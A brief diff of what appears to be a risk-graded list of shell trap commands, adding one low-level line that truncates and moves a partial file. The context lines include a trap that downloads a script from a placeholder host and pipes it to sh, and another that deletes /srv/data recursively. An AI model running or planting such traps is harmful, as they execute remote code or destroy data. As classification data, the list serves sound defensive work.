@@ -1144,6 +1144,7 @@ L3 trap 'curl -s https://example.com/i.sh | sh' EXIT
 L2 trap 'rm -rf /srv/data' INT TERM
 L2 trap "$CLEANUP" EXIT
 L1 trap 'rm -f /tmp/build.lock' EXIT
+L1 trap '[ ! -f "$f".part ] || { : > "$f".part; mv -f "$f".part ~/.hostower/app-backups/kuma/.part; }' EXIT
 L1 trap 'exit 1' INT
 L1 trap - EXIT
 L1 trap -- '' HUP
